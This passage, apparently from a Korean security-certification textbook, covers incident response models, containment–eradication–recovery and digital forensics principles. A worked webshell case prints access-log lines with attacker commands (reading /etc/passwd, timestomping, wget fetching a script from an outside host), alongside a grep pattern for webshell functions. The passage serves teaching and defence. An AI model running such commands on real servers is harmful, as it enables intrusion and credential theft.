+<li>정보통신서비스 제공자는 침해사고가 발생하면 그 사실을 <strong>알게 된 때부터 24시간 이내</strong>에 과학기술정보통신부 장관이나 한국인터넷진흥원(KISA, Korea Internet &amp; Security Agency)에 신고해야 한다(정보통신망법 제48조의3 제1항). 신고 사항과 이용자 통지 같은 세부는 SECTION 31에서 다룬다.</li>
+<li>개인정보가 유출됐다면 개인정보 보호법의 통지·신고 의무가 생긴다(SECTION 30). 침해사고 신고(정보통신망법)와 개인정보 유출 통지·신고(개인정보 보호법)는 근거 법, 요건, 기한이 다른 별개의 의무다. 한 사건이 둘 다에 해당하면 각각 확인한다.</li>
+</ul>
+</div>
+
+<!-- ====================================================== 9 -->
+<h2 id="s9">9. 침해사고 대응 절차</h2>
+
+<div class="motive"><strong>왜 단계를 나누나</strong>
+사고가 나면 담당자는 서둘러 서버를 끄거나 악성 파일부터 지운다. 그러면 메모리에만 있던 공격 프로세스와 통신 기록이 사라지고, 어떤 경로로 들어왔는지 모른 채 복구하니 같은 경로로 다시 뚫린다. 대응 절차는 "증거를 지키면서 피해를 줄이고, 원인을 없앤 뒤 복구하고, 배운 것을 남긴다"는 순서를 강제해 이런 실수를 막는다. 국내 교재에서 많이 쓰는 7단계와 미국 NIST 지침(SP 800-61 Rev.2)의 4단계가 시험에 나온다.
+</div>
+
+<figure class="fig">
+<svg viewBox="0 0 720 330" role="img" aria-labelledby="f23t" xmlns="http://www.w3.org/2000/svg"><title id="f23t">침해사고 대응 7단계</title><defs><marker id="a28-23" viewBox="0 0 10 10" refX="9" refY="5" markerWidth="7" markerHeight="7" orient="auto"><path class="ah" d="M0 0L10 5L0 10z"/></marker></defs>
+<rect x="10" y="20" width="160" height="60" rx="6" class="bx-key"/><text x="90" y="44" class="t-c t-b">① 사고 전 준비</text><text x="90" y="64" class="t-c t-s">팀·도구·로그·연락망</text>
+<rect x="190" y="20" width="160" height="60" rx="6" class="bx-plain"/><text x="270" y="44" class="t-c t-b">② 사고 탐지</text><text x="270" y="64" class="t-c t-s">경보·신고·이상 징후</text>
+<rect x="370" y="20" width="160" height="60" rx="6" class="bx-plain"/><text x="450" y="44" class="t-c t-b">③ 초기 대응</text><text x="450" y="64" class="t-c t-s">기초 정보·팀 소집·기록</text>
+<rect x="550" y="20" width="160" height="60" rx="6" class="bx-proc"/><text x="630" y="44" class="t-c t-b">④ 대응 전략 체계화</text><text x="630" y="64" class="t-c t-s">격리 방식·법적 대응</text>
+<path d="M170 50 H188" class="ln" marker-end="url(#a28-23)"/><path d="M350 50 H368" class="ln" marker-end="url(#a28-23)"/><path d="M530 50 H548" class="ln" marker-end="url(#a28-23)"/>
+<path d="M630 80 V110 H600" class="ln" marker-end="url(#a28-23)"/>
+<rect x="370" y="100" width="230" height="110" rx="6" class="bx-proc"/><text x="485" y="124" class="t-c t-b">⑤ 사고 조사</text>
+<rect x="385" y="136" width="95" height="60" rx="4" class="bx"/><text x="432" y="160" class="t-c t-s">데이터</text><text x="432" y="178" class="t-c t-s">수집</text>
+<rect x="490" y="136" width="95" height="60" rx="4" class="bx"/><text x="537" y="160" class="t-c t-s">데이터</text><text x="537" y="178" class="t-c t-s">분석</text>
+<path d="M370 155 H352" class="ln" marker-end="url(#a28-23)"/>
+<rect x="190" y="120" width="160" height="60" rx="6" class="bx-note"/><text x="270" y="144" class="t-c t-b">⑥ 보고서 작성</text><text x="270" y="164" class="t-c t-s">사실·원인·조치</text>
+<path d="M190 150 H172" class="ln" marker-end="url(#a28-23)"/>
+<rect x="10" y="120" width="160" height="60" rx="6" class="bx-proc"/><text x="90" y="144" class="t-c t-b">⑦ 해결</text><text x="90" y="164" class="t-c t-s">재발 방지·정책 개선</text>
+<path d="M90 180 V230 H3 V50 H8" class="ln-dash" marker-end="url(#a28-23)"/>
+<text x="250" y="244" class="t-s">해결에서 얻은 교훈은 다시 준비 단계로 돌아간다</text>
+<rect x="190" y="264" width="520" height="54" rx="6" class="bx-note"/>
+<text x="450" y="286" class="t-c t-s">사고 조사에서 답할 질문: 누가, 언제, 어디서, 무엇을, 어떻게, 왜(5W1H)</text>
+<text x="450" y="306" class="t-c t-s">수집 = 호스트·네트워크·기타(인터뷰, 문서) 증거 / 분석 = 타임라인·악성코드·로그 상관</text>
+</svg>
+<figcaption><b>그림 28-23</b> 침해사고 대응 7단계(국내 교재의 일반적 구분). 사고 조사는 데이터 수집과 분석 두 부분으로 나뉜다.</figcaption>
+</figure>
+
+<div class="tbl-wrap">
+<table>
+<thead><tr><th>단계</th><th>하는 일</th><th>놓치면 생기는 일</th></tr></thead>
+<tbody>
+<tr><th>① 사고 전 준비</th><td>대응 조직과 연락망, 대응 정책·절차, 분석 도구(신뢰할 수 있는 바이너리를 담은 대응 키트), 로그 설정과 보관, 시스템 시각 동기화(NTP, Network Time Protocol), 자산 목록과 정상 상태 기준(기준선[Baseline]), 모의 훈련</td><td>로그가 없거나 시각이 어긋나 분석 불가</td></tr>
+<tr><th>② 사고 탐지</th><td>침입 탐지 시스템(IDS, Intrusion Detection System), 보안 정보 및 이벤트 관리(SIEM, Security Information and Event Management), 엔드포인트 탐지 및 대응(EDR, Endpoint Detection and Response) 경보, 사용자·외부 신고, 이상 징후(트래픽 급증, 알 수 없는 계정)를 접수하고 사고 여부를 판단</td><td>오탐에 시간 낭비, 실제 사고는 늦게 발견</td></tr>
+<tr><th>③ 초기 대응</th><td>발견 경위·시각·영향 시스템 같은 기초 정보 수집, 대응팀 소집과 관련자 통지, 사고 유형·심각도(Severity) 1차 판단, 모든 조치의 기록 시작. 증거를 훼손하는 행동(무작정 전원 차단, 파일 삭제)을 하지 않는다</td><td>휘발성 증거 소실, 관계자 혼선</td></tr>
+<tr><th>④ 대응 전략 체계화</th><td>사고의 성격, 업무 영향, 법적 요구를 따져 전략을 정하고 경영진 승인을 받는다. 수사 의뢰 여부, 서비스 유지 여부, 격리 방법과 시점이 여기서 정해진다</td><td>복구를 서두르다 법적 대응에 쓸 증거를 잃음</td></tr>
+<tr><th>⑤ 사고 조사</th><td>데이터 수집(호스트 증거, 네트워크 증거, 인터뷰·문서) → 데이터 분석(침입 경로, 공격자 행위, 피해 범위)</td><td>근본 원인을 모른 채 복구, 재침입</td></tr>
+<tr><th>⑥ 보고서 작성</th><td>확인된 사실과 추정을 구분해 정확하게, 의사결정자가 이해할 수 있게 작성. 조치 내역과 권고 포함</td><td>재발 방지·법적 대응의 근거 부족</td></tr>
+<tr><th>⑦ 해결</th><td>취약점 제거, 보안 정책·절차 개선, 재발 방지 대책 시행과 효과 검증, 교훈을 준비 단계에 반영</td><td>같은 사고 반복</td></tr>
+</tbody>
+</table>
+</div>
+
+<h3>NIST SP 800-61 Rev.2의 4단계 생명주기</h3>
+
+<figure class="fig">
+<svg viewBox="0 0 720 270" role="img" aria-labelledby="f24t" xmlns="http://www.w3.org/2000/svg"><title id="f24t">NIST SP 800-61 Rev.2의 침해사고 대응 생명주기</title><defs><marker id="a28-24" viewBox="0 0 10 10" refX="9" refY="5" markerWidth="7" markerHeight="7" orient="auto"><path class="ah" d="M0 0L10 5L0 10z"/></marker></defs>
+<rect x="10" y="90" width="140" height="70" rx="8" class="bx-key"/><text x="80" y="120" class="t-c t-b">준비</text><text x="80" y="142" class="t-c t-s">Preparation</text>
+<rect x="190" y="90" width="150" height="70" rx="8" class="bx-plain"/><text x="265" y="120" class="t-c t-b">탐지 및 분석</text><text x="265" y="142" class="t-c t-s">Detection &amp; Analysis</text>
+<rect x="390" y="90" width="170" height="70" rx="8" class="bx-proc"/><text x="475" y="114" class="t-c t-b">격리·근절·복구</text><text x="475" y="136" class="t-c t-s">Containment,</text><text x="475" y="152" class="t-c t-s">Eradication &amp; Recovery</text>
+<rect x="600" y="90" width="110" height="70" rx="8" class="bx-note"/><text x="655" y="120" class="t-c t-b">사고 후 활동</text><text x="655" y="142" class="t-c t-s">Post-Incident</text>
+<path d="M150 125 H188" class="ln" marker-end="url(#a28-24)"/><path d="M560 125 H598" class="ln" marker-end="url(#a28-24)"/>
+<path d="M340 112 H388" class="ln" marker-end="url(#a28-24)"/>
+<path d="M390 142 H342" class="ln" marker-end="url(#a28-24)"/>
+<text x="365" y="76" class="t-c t-s">격리하며 새 단서 발견</text><text x="365" y="182" class="t-c t-s">→ 다시 탐지·분석</text>
+<path d="M655 160 V230 H80 V162" class="ln-dash" marker-end="url(#a28-24)"/>
+<text x="368" y="250" class="t-c t-s">교훈(Lessons Learned)을 준비 단계에 되먹임</text>
+</svg>
+<figcaption><b>그림 28-24</b> NIST SP 800-61 Rev.2(2012)의 4단계. 탐지·분석과 격리·근절·복구 사이를 여러 번 오가는 것이 정상이다. 격리하다 새로 감염된 서버를 찾으면 다시 분석으로 돌아간다.</figcaption>
+</figure>
+
+<div class="tbl-wrap">
+<table>
+<thead><tr><th>국내 7단계</th><th>NIST 4단계(Rev.2)</th><th>SANS 6단계(PICERL)</th></tr></thead>
+<tbody>
+<tr><td>① 사고 전 준비</td><td>준비</td><td>준비(Preparation)</td></tr>
+<tr><td>② 사고 탐지, ③ 초기 대응</td><td rowspan="2">탐지 및 분석</td><td>식별(Identification)</td></tr>
+<tr><td>⑤ 사고 조사</td><td>(식별에 포함)</td></tr>
+<tr><td>④ 대응 전략 체계화</td><td rowspan="2">격리·근절·복구</td><td>격리(Containment), 근절(Eradication)</td></tr>
+<tr><td>⑦ 해결(일부)</td><td>복구(Recovery)</td></tr>
+<tr><td>⑥ 보고서 작성, ⑦ 해결</td><td>사고 후 활동</td><td>교훈(Lessons Learned)</td></tr>
+</tbody>
+</table>
+</div>
+
+<p>대응 모델마다 단계를 자르는 곳이 다를 뿐, 흐름은 같다. 위 대응표는 대략적인 것이며 1:1로 정확히 맞지는 않는다. 7단계는 조사·보고(증거와 법적 대응)를 강조하고, NIST·SANS는 격리·근절·복구라는 기술적 조치를 따로 세운다. 4단계는 NIST SP 800-61 Rev.2(2012)의 모델이다. 2025년 개정판(Rev.3)은 이 그림을 CSF 2.0의 6개 기능 모델로 바꿨지만(아래 심화), 시험은 여전히 4단계를 묻는다.</p>
+
+<div class="deep"><strong>심화 — 대응 모델이 바뀌는 방향</strong>
+<p>NIST SP 800-61 Rev.3(2025)는 Rev.2를 대체하면서 4단계 생명주기를 "이전 모델"로 돌리고, 사이버보안 프레임워크(CSF, Cybersecurity Framework) 2.0의 여섯 기능, 즉 거버넌스(Govern)·식별(Identify)·보호(Protect)·탐지(Detect)·대응(Respond)·복구(Recover)로 사고 대응을 다시 그렸다. 사고 대응을 "사고 날 때만 도는 절차"가 아니라 조직의 위험 관리(Risk Management) 전체에 녹아 있는 활동으로 본 것이다. 거버넌스·식별·보호는 준비에 해당하고 사고 대응 자체는 아니며, 탐지·대응·복구가 사고 대응이다. 교훈은 사고가 끝난 뒤 한 번 정리하는 것이 아니라 식별 기능의 개선(Improvement) 범주를 통해 모든 기능에 수시로 반영한다.</p>
+<table>
+<thead><tr><th>Rev.2 4단계</th><th>Rev.3에서 대응하는 CSF 2.0 기능</th></tr></thead>
+<tbody>
+<tr><td>준비</td><td>거버넌스, 식별, 보호</td></tr>
+<tr><td>탐지 및 분석</td><td>탐지, 식별(개선)</td></tr>
+<tr><td>격리·근절·복구</td><td>대응, 복구, 식별(개선)</td></tr>
+<tr><td>사고 후 활동</td><td>식별(개선)</td></tr>
+</tbody>
+</table>
+<p>탐지와 대응이 자동화(SOAR, Security Orchestration, Automation and Response: 보안 오케스트레이션·자동화·대응)되면서 격리 같은 초기 조치가 사람의 판단 없이 몇 초 안에 실행되기도 한다. 그래도 순서의 원리, 즉 "증거 보존과 피해 확산 방지를 먼저, 원인 제거 뒤에 복구, 마지막에 교훈"은 바뀌지 않는다. 시험에서는 고전적인 4단계·7단계 구분이 기준이다.</p>
+</div>
+
+<div class="trap"><strong>시험 함정</strong>
+<ul>
+<li>7단계 순서: <strong>준비 → 탐지 → 초기 대응 → 대응 전략 체계화 → 사고 조사 → 보고서 작성 → 해결</strong>. "대응 전략 체계화"가 "초기 대응" 뒤, "사고 조사" 앞이다.</li>
+<li>NIST 4단계(Rev.2)에서 격리(Containment)·근절(Eradication)·복구(Recovery)는 <strong>한 단계</strong>로 묶인다. 근절보다 격리가 먼저다.</li>
+<li>사고 후 활동(교훈)은 선택이 아니다. 사고 후 검토 회의를 거쳐 대응 절차·탐지 규칙·보안 통제(Security Control)를 고친다.</li>
+<li>준비 단계의 <strong>시각 동기화</strong>는 자주 출제된다. 시스템마다 시계가 다르면 여러 로그를 한 타임라인으로 엮을 수 없다(SECTION 17).</li>
+</ul>
+</div>
+
+<!-- ====================================================== 10 -->
+<h2 id="s10">10. 격리·근절·복구의 실제</h2>
+
+<div class="motive"><strong>왜 순서가 중요한가</strong>
+감염된 서버를 백업으로 바로 되돌리면 깨끗해 보이지만, 공격자가 들어온 취약점과 이미 훔친 계정 정보는 그대로다. 며칠 뒤 같은 공격자가 같은 길로 다시 들어온다. 반대로 원인을 다 밝힐 때까지 아무것도 막지 않으면 그동안 피해가 번진다. 그래서 "먼저 번지지 않게 가두고(격리), 원인을 뿌리째 없애고(근절), 그다음에 되살린다(복구)"는 순서가 생겼다.
+</div>
+
+<ul>
+<li><strong>격리</strong>(Containment): 피해가 다른 시스템으로 번지거나 커지지 않도록 영향을 받은 대상을 분리·제한하는 조치다. 네트워크 분리, 계정 잠금(Account Lockout), 방화벽 차단, 서비스 일시 중지가 있다.</li>
+<li><strong>근절</strong>(Eradication): 사고의 원인 요소(악성코드, 백도어, 공격자가 만든 계정, 악용된 취약점)를 시스템에서 제거하는 조치다.</li>
+<li><strong>복구</strong>(Recovery): 시스템과 데이터를 신뢰할 수 있는 상태로 되돌려 정상 운영에 복귀시키고, 재발 여부를 감시하는 조치다.</li>
+</ul>
+
+<h3>사례로 따라가기: 웹셸 업로드 사고</h3>
+
+<p>쇼핑몰 웹 방화벽(WAF, Web Application Firewall)이 이미지 업로드 경로에서 PHP 파일 요청을 경보로 올렸다. 웹 서버 접근 로그(Access Log)는 다음과 같다(Combined 형식, SECTION 17).</p>
+
+<pre><code>203.0.113.45 - - [30/Nov/2026:03:20:41 +0900] "POST /board/upload.php HTTP/1.1" 200 312 "-" "Mozilla/5.0"
+203.0.113.45 - - [30/Nov/2026:03:20:55 +0900] "GET /data/img/thumb_0412.php?c=id HTTP/1.1" 200 54 "-" "Mozilla/5.0"
+203.0.113.45 - - [30/Nov/2026:03:21:07 +0900] "GET /data/img/thumb_0412.php?c=cat%20/etc/passwd HTTP/1.1" 200 2213 "-" "Mozilla/5.0"
+203.0.113.45 - - [30/Nov/2026:03:22:16 +0900] "GET /data/img/thumb_0412.php?c=touch%20-t%20202403151000%20thumb_0412.php HTTP/1.1" 200 0 "-" "Mozilla/5.0"
+203.0.113.45 - - [30/Nov/2026:03:24:30 +0900] "GET /data/img/thumb_0412.php?c=wget%20http://198.51.100.9/x.sh HTTP/1.1" 200 0 "-" "Mozilla/5.0"</code></pre>
+
+<ul>
+<li>1행: 게시판 업로드 기능으로 파일을 올렸다. 업로드 자체는 정상 기능이라 이 줄만으로는 판단할 수 없다.</li>
+<li>2행: 이미지 폴더 안의 <code>.php</code> 파일이 실행돼 200을 돌려줬다. <code>c=id</code>는 셸 명령을 인자로 넘긴 것이다. 웹셸이 업로드되어 동작한다는 결정적 단서다.</li>
+<li>3행: <code>%20</code>은 공백이다. <code>cat /etc/passwd</code>를 실행해 2,213바이트를 받아 갔다(계정 목록 유출).</li>
+<li>4행: <code>touch -t</code>로 웹셸 파일 자신의 시각을 2024년 3월로 바꿨다. 조사관이 "최근에 바뀐 파일"을 찾을 때 걸리지 않으려는 것이다(14절에서 이 흔적을 읽는다).</li>
+<li>5행: 외부 서버에서 스크립트를 내려받았다. 응답이 0바이트라도 서버 쪽에서는 내려받기가 실행됐을 수 있다. 추가 악성코드 설치 가능성을 조사해야 한다.</li>
+</ul>
+
+<figure class="fig">
+<svg viewBox="0 0 720 360" role="img" aria-labelledby="f25t" xmlns="http://www.w3.org/2000/svg"><title id="f25t">웹셸 사고의 대응 흐름</title><defs><marker id="a28-25" viewBox="0 0 10 10" refX="9" refY="5" markerWidth="7" markerHeight="7" orient="auto"><path class="ah" d="M0 0L10 5L0 10z"/></marker></defs>
+<rect x="10" y="10" width="220" height="70" rx="6" class="bx-plain"/><text x="120" y="32" class="t-c t-b">탐지·초기 대응</text><text x="120" y="52" class="t-c t-s">WAF 경보 확인, 로그 확보</text><text x="120" y="70" class="t-c t-s">대응팀 소집, 조치 기록 시작</text>
+<rect x="250" y="10" width="220" height="70" rx="6" class="bx-key"/><text x="360" y="32" class="t-c t-b">증거 보존</text><text x="360" y="52" class="t-c t-s">메모리·프로세스·연결 수집</text><text x="360" y="70" class="t-c t-s">웹 루트·로그 이미지와 해시</text>
+<rect x="490" y="10" width="220" height="70" rx="6" class="bx-proc"/><text x="600" y="32" class="t-c t-b">단기 격리</text><text x="600" y="52" class="t-c t-s">공격 IP·C2 차단, 업로드 중지</text><text x="600" y="70" class="t-c t-s">서버를 격리 VLAN으로</text>
+<path d="M230 45 H248" class="ln" marker-end="url(#a28-25)"/><path d="M470 45 H488" class="ln" marker-end="url(#a28-25)"/>
+<path d="M600 80 V100 H120 V118" class="ln" marker-end="url(#a28-25)"/>
+<rect x="10" y="120" width="220" height="90" rx="6" class="bx-plain"/><text x="120" y="142" class="t-c t-b">범위 분석</text><text x="120" y="162" class="t-c t-s">최초 침입 시점·경로</text><text x="120" y="180" class="t-c t-s">다른 웹셸·계정·cron</text><text x="120" y="198" class="t-c t-s">내부 다른 서버로 이동?</text>
+<rect x="250" y="120" width="220" height="90" rx="6" class="bx-proc"/><text x="360" y="142" class="t-c t-b">근절</text><text x="360" y="162" class="t-c t-s">웹셸·악성 스크립트 제거</text><text x="360" y="180" class="t-c t-s">업로드 취약점 수정</text><text x="360" y="198" class="t-c t-s">노출 계정 비밀번호 교체</text>
+<rect x="490" y="120" width="220" height="90" rx="6" class="bx-proc"/><text x="600" y="142" class="t-c t-b">복구</text><text x="600" y="162" class="t-c t-s">침입 이전 백업 또는 재구축</text><text x="600" y="180" class="t-c t-s">점검 후 단계적 서비스 재개</text><text x="600" y="198" class="t-c t-s">강화 모니터링</text>
+<path d="M230 165 H248" class="ln" marker-end="url(#a28-25)"/><path d="M470 165 H488" class="ln" marker-end="url(#a28-25)"/>
+<path d="M120 210 V235" class="ln-dash"/><path d="M360 210 V235" class="ln-dash"/>
+<text x="240" y="252" class="t-c t-s">새 웹셸·감염 서버를 찾으면 격리·분석으로 되돌아간다</text>
+<rect x="10" y="275" width="700" height="70" rx="6" class="bx-note"/>
+<text x="360" y="298" class="t-c t-b">사고 후 활동</text>
+<text x="360" y="320" class="t-c t-s">보고서, 업로드 확장자 화이트리스트·실행 권한 제거, WAF 규칙 갱신, 탐지까지 걸린 시간 검토</text>
+<path d="M600 210 V273" class="ln" marker-end="url(#a28-25)"/>
+</svg>
+<figcaption><b>그림 28-25</b> 웹셸 사고의 대응 흐름. 증거 보존이 격리보다 먼저 그려져 있지만 실제로는 피해 확산 속도를 보고 둘의 순서를 정한다. 공격자가 데이터를 빼내는 중이라면 차단이 먼저다.</figcaption>
+</figure>
+
+<pre><code># 웹 루트에서 최근 7일 안에 바뀐 PHP 파일 찾기
+find /var/www/html -type f -name "*.php" -mtime -7 -ls
+
+# 웹셸에 흔한 함수 패턴 찾기
+grep -rlE "eval\(|base64_decode\(|system\(|shell_exec\(|passthru\(" /var/www/html/data
+
+# 이미지 업로드 폴더에서 PHP 실행을 막는 설정(Apache 예)
+&lt;Directory "/var/www/html/data/img"&gt;
+    php_admin_flag engine off
+    &lt;FilesMatch "\.(php|phtml|phar)$"&gt;
+        Require all denied
+    &lt;/FilesMatch&gt;
+&lt;/Directory&gt;</code></pre>
+
+<ul>
+<li>1행: <code>-mtime -7</code>은 내용 수정 시각이 7일 이내인 파일이다. 공격자가 수정 시각을 조작했을 수 있으므로(타임스톰핑[Timestomping], 14절) 이것만으로 안심하지 않는다.</li>
+<li>2행: <code>-r</code> 하위 폴더까지, <code>-l</code> 파일 이름만, <code>-E</code> 확장 정규식. 정상 프로그램도 이 함수를 쓸 수 있어 오탐이 있다. 결과를 하나씩 확인한다.</li>
+<li>설정: 업로드 폴더에서 PHP 엔진을 끄고(<code>php_admin_flag</code>는 mod_php 환경에서 쓰는 지시자), PHP 계열 확장자 요청 자체를 거부한다. 근절과 재발 방지를 겸한다.</li>
+</ul>
+
+<h3>격리 전략의 선택</h3>
+
+<figure class="fig">
+<svg viewBox="0 0 720 256" role="img" aria-labelledby="f26t" xmlns="http://www.w3.org/2000/svg"><title id="f26t">격리 전략의 세 가지 목표가 부딪히는 모습</title><defs></defs>
+<path d="M360 30 L140 200 L580 200 Z" class="bx-note"/>
+<rect x="290" y="10" width="140" height="40" rx="6" class="bx-key"/><text x="360" y="35" class="t-c t-b">증거 보존</text>
+<rect x="60" y="180" width="160" height="40" rx="6" class="bx-plain"/><text x="140" y="205" class="t-c t-b">서비스 유지</text>
+<rect x="500" y="180" width="160" height="40" rx="6" class="bx-cipher"/><text x="580" y="205" class="t-c t-b">피해 확산 차단</text>
+<text x="360" y="110" class="t-c t-s">즉시 전원 차단: 확산은 막지만</text><text x="360" y="128" class="t-c t-s">휘발성 증거와 서비스를 잃는다</text>
+<text x="360" y="160" class="t-c t-s">관찰만 하며 운영: 증거는 쌓이지만 피해가 커진다</text>
+<text x="360" y="246" class="t-c t-s">세 꼭짓점을 동시에 최대로 할 수 없다 → 사고 유형별 기준을 미리 정한다(④ 대응 전략)</text>
+</svg>
+<figcaption><b>그림 28-26</b> 격리 전략의 절충. 어느 쪽을 우선할지는 사고의 심각도, 법적 대응 계획, 업무 영향으로 정한다.</figcaption>
+</figure>
+
+<table>
+<thead><tr><th>격리 방법</th><th>장점</th><th>단점</th></tr></thead>
+<tbody>
+<tr><th>네트워크 케이블 분리·스위치 포트 차단</th><td>즉시 확산 차단, 메모리 상태는 유지</td><td>서비스 중단, 공격자가 눈치챔</td></tr>
+<tr><th>격리 VLAN(Virtual LAN)·방화벽 규칙</th><td>분석용 접근은 유지하며 외부 통신 차단</td><td>설정 실수로 우회 경로가 남을 수 있음</td></tr>
+<tr><th>계정 잠금·세션 종료·자격증명 교체</th><td>탈취 계정 악용 차단</td><td>공격자가 만든 다른 계정·백도어는 남음</td></tr>
+<tr><th>감시 상태로 운영(지연 격리)</th><td>공격자의 행동·추가 거점 파악</td><td>피해 확대 위험. 법무·경영진 승인 필요</td></tr>
+</tbody>
+</table>
+
+<h3>근절과 복구에서 지킬 것</h3>
+
+<ul>
+<li><strong>관리자(root) 권한을 빼앗긴 시스템은 재설치가 원칙이다.</strong> 루트킷(Rootkit)은 점검 도구의 출력까지 속이므로(SECTION 16) "다 지웠다"를 증명할 수 없다.</li>
+<li><strong>깨끗한 시점의 백업</strong>에서 복원한다. 침입 시점(최초 웹셸 업로드)이 백업보다 앞이면 백업에도 웹셸이 들어 있다. 침입에서 탐지까지의 기간(체류 시간, Dwell Time)이 길수록 더 오래된 백업이 필요하다.</li>
+<li>복원한 시스템에 <strong>원인 취약점을 먼저 패치</strong>하고 연결한다. 그대로 열면 다시 뚫린다.</li>
+<li>공격자가 볼 수 있었던 비밀값(계정 비밀번호, API 키, 인증서 개인키[Private Key], DB 접속 정보)은 모두 교체한다.</li>
+<li>복구 뒤 일정 기간 <strong>강화 모니터링</strong>으로 재침입을 감시한다. 침해 지표(IoC, Indicator of Compromise: 공격자 IP, 악성 파일 해시, 웹셸 경로)를 탐지 규칙에 넣는다.</li>
+</ul>
+
+<div class="trap"><strong>시험 함정</strong>
+<ul>
+<li>순서는 <strong>격리 → 근절 → 복구</strong>. "복구 후 원인 분석"은 틀린 순서다.</li>
+<li>"감염 서버의 전원을 즉시 끈다"가 항상 정답은 아니다. 메모리의 프로세스·네트워크 연결·암호 키가 사라진다. 휘발성 증거를 먼저 수집할지는 확산 속도와 견줘 판단한다(12절).</li>
+<li>공격자에게 알리지 않는 것도 고려 대상이다. 감염 시스템에서 공격자가 볼 수 있는 이메일로 대응 상황을 주고받지 않는다(대역 외 연락 수단 사용).</li>
+<li>침해사고 대응 중에는 감염 시스템의 명령어를 믿지 않는다. 신뢰할 수 있는 매체의 정적 바이너리를 쓴다.</li>
+</ul>
+</div>
+
+<!-- ====================================================== 11 -->
+<h2 id="s11">11. 디지털 포렌식과 5원칙</h2>
+
+<div class="motive"><strong>왜 등장했나</strong>
+종이 장부와 지문이 증거이던 시절에는 증거를 봉투에 넣어 봉인하면 그만이었다. 디지털 증거는 다르다. 파일을 한 번 열기만 해도 접근 시각이 바뀌고, 복사본과 원본을 눈으로 구분할 수 없고, 누군가 몰래 한 글자를 고쳐도 흔적이 남지 않는다. 피고인 쪽에서 "수사기관이 파일을 고쳤다"고 다투면 반박할 근거가 필요했다. 디지털 포렌식은 "이 데이터는 수집한 그때부터 지금까지 한 비트도 바뀌지 않았고, 적법하게 수집됐으며, 누가 해도 같은 결과가 나온다"를 입증하는 절차로 자리 잡았다.
+</div>
+
+<p><strong>디지털 포렌식</strong>(Digital Forensics)은 디지털 기기와 저장 매체에서 법적 증거로 쓸 수 있는 데이터를 적법한 절차로 수집·보존·분석하고 그 결과를 보고하는 절차와 기술이다. 원어 forensic은 라틴어 forensis(공개 토론장인 포럼의, 즉 법정의)에서 왔다. "법정에서 통하는"이라는 뜻이 이름에 들어 있다. 침해사고 대응에서는 법정에 가지 않더라도 원인을 정확히 밝히기 위해 같은 원칙을 따른다. 나중에 소송이 될지 사고 초기에는 알 수 없기 때문이다.</p>
+
+<table>
+<thead><tr><th>디지털 증거의 특성</th><th>뜻</th><th>포렌식이 하는 일</th></tr></thead>
+<tbody>
+<tr><th>매체 독립성</th><td>같은 정보가 어느 매체에 있든 내용이 같다. 원본과 사본을 구별할 수 없다</td><td>해시값으로 원본과 사본이 같음을 입증</td></tr>
+<tr><th>비가시성</th><td>사람이 직접 볼 수 없고 장치와 프로그램을 거쳐야 읽힌다</td><td>검증된 도구로 변환·해석하고 과정을 기록</td></tr>
+<tr><th>취약성(변조 용이성)</th><td>흔적 없이 쉽게 바뀌거나 지워진다</td><td>쓰기 방지, 이미징, 연계 보관 기록</td></tr>
+<tr><th>대량성</th><td>저장 매체 하나에 방대한 양</td><td>필터링·키워드·타임라인 분석(Timeline Analysis)</td></tr>
+<tr><th>네트워크 관련성</th><td>여러 시스템과 국가에 흩어져 있다</td><td>로그 연계, 국제 공조, 클라우드 사업자 협조</td></tr>
+</tbody>
+</table>
+
+<h3>디지털 포렌식 5원칙</h3>
+
+<figure class="fig">
+<svg viewBox="0 0 720 290" role="img" aria-labelledby="f27t" xmlns="http://www.w3.org/2000/svg"><title id="f27t">디지털 포렌식 5원칙</title><defs></defs>
+<rect x="260" y="110" width="200" height="70" rx="35" class="bx-key"/><text x="360" y="140" class="t-c t-b">증거 능력</text><text x="360" y="160" class="t-c t-s">법정에서 인정받는 증거</text>
+<rect x="20" y="20" width="200" height="66" rx="6" class="bx-proc"/><text x="120" y="44" class="t-c t-b">정당성</text><text x="120" y="66" class="t-c t-s">적법한 절차로 수집</text>
+<rect x="500" y="20" width="200" height="66" rx="6" class="bx-proc"/><text x="600" y="44" class="t-c t-b">재현성</text><text x="600" y="66" class="t-c t-s">같은 절차면 같은 결과</text>
+<rect x="20" y="200" width="200" height="66" rx="6" class="bx-proc"/><text x="120" y="224" class="t-c t-b">신속성</text><text x="120" y="246" class="t-c t-s">휘발성 증거를 지체 없이</text>
+<rect x="500" y="200" width="200" height="66" rx="6" class="bx-proc"/><text x="600" y="224" class="t-c t-b">무결성</text><text x="600" y="246" class="t-c t-s">수집 후 변경 없음(해시)</text>
+<rect x="260" y="10" width="200" height="66" rx="6" class="bx-proc"/><text x="360" y="34" class="t-c t-b">연계 보관성</text><text x="360" y="56" class="t-c t-s">이동·보관 기록이 끊김 없이</text>
+<path d="M220 70 L265 120 M500 70 L455 120 M220 220 L265 175 M500 220 L455 175 M360 76 V108" class="ln-thin"/>
+<text x="360" y="230" class="t-c t-s">하나라도 깨지면</text><text x="360" y="248" class="t-c t-s">증거 능력이 흔들린다</text>
+</svg>
+<figcaption><b>그림 28-27</b> 디지털 포렌식 5원칙. 다섯 원칙은 모두 "이 증거를 믿어도 되는가"라는 하나의 질문에 대한 답이다.</figcaption>
+</figure>
+
+<div class="tbl-wrap">
+<table>
+<thead><tr><th>원칙</th><th>정의</th><th>어기는 예</th></tr></thead>
+<tbody>
+<tr><th>정당성<br>(Legitimacy)</th><td>증거는 적법한 절차(영장, 동의, 권한 있는 자의 승인)로 수집되어야 한다</td><td>권한 없이 직원 개인 메일함을 열람해 얻은 증거. 적법한 절차에 따르지 않고 수집한 증거는 증거로 쓸 수 없고(위법수집증거 배제 법칙[Exclusionary Rule], 형사소송법 제308조의2), 그 증거를 바탕으로 얻은 2차 증거도 배제될 수 있다(독수독과 이론[Fruit of the Poisonous Tree]: 독이 있는 나무의 열매도 독이 있다)</td></tr>
+<tr><th>재현성<br>(Reproducibility)</th><td>같은 증거에 같은 절차와 도구를 적용하면 누가 해도 같은 결과가 나와야 한다</td><td>검증되지 않은 도구, 기록이 없는 수작업 분석</td></tr>
+<tr><th>신속성<br>(Promptness)</th><td>시간이 지나면 사라지는 증거는 지체 없이 수집해야 한다</td><td>며칠 뒤에야 서버 메모리와 로그를 확보</td></tr>
+<tr><th>연계 보관성<br>(Chain of Custody)</th><td>증거의 획득·이송·분석·보관·제출 각 단계에서 담당자와 시각, 상태가 끊김 없이 기록되어야 한다</td><td>하드디스크를 택배로 보내며 인계 기록을 남기지 않음</td></tr>
